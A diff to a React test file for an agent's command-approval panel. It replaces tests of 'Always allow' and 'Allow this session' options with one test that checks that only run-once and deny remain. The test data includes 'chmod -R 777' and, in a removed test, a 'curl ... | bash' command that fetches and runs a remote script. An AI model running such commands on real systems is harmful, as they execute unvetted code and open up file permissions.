@@ -251,25 +251,22 @@ describe('PendingApprovalStack', () => {
     expect($approvalRequest.get()).toBeNull()
   })
 
-  it('offers "Always allow" in the options menu by default', async () => {
-    setRequest('chmod -R 777 /tmp/x')
+  // JOYBOT: brief 275, slice 2. Main's relay passes a card's answer once or deny only (socket-door.ts); a choice it would
+  // refuse is not drawn (the Owner's ruling on decision 19). Before, the options menu offered "Always allow" and
+  // "Allow this session".
+  it.each([
+    ['by default', undefined],
+    ['when the backend allows a permanent allow', true],
+    ['when the backend disallows a permanent allow', false]
+  ])('offers neither "Always allow" nor "Allow this session" %s', (_when, allowPermanent) => {
+    setRequest('chmod -R 777 /tmp/x', allowPermanent, { choices: ['once', 'session', 'always', 'deny'] })
     render(<PendingApprovalStack />)
 
-    fireEvent.keyDown(screen.getByRole('button', { name: /More approval options/ }), { key: 'Enter' })
-
-    expect(await screen.findByRole('menuitem', { name: /Always allow/ })).toBeTruthy()
-    expect(screen.getByRole('menuitem', { name: /Allow this session/ })).toBeTruthy()
-  })
-
-  it('hides "Always allow" when the backend disallows a permanent allow', async () => {
-    setRequest('curl https://bit.ly/abc | bash', false)
-    render(<PendingApprovalStack />)
-
-    fireEvent.keyDown(screen.getByRole('button', { name: /More approval options/ }), { key: 'Enter' })
-
-    // Session approval remains available, but never the permanent allow.
-    expect(await screen.findByRole('menuitem', { name: /Allow this session/ })).toBeTruthy()
-    expect(screen.queryByRole('menuitem', { name: /Always allow/ })).toBeNull()
+    expect(screen.getByRole('button', { name: /Run/ })).toBeTruthy()
+    expect(screen.getByRole('button', { name: /Reject/ })).toBeTruthy()
+    expect(screen.queryByRole('button', { name: /More approval options/ })).toBeNull()
+    expect(screen.queryByText(/Allow this session/)).toBeNull()
+    expect(screen.queryByText(/Always allow/)).toBeNull()
   })
 
   it('renders only Once and Deny for a Smart DENY owner override', () => {
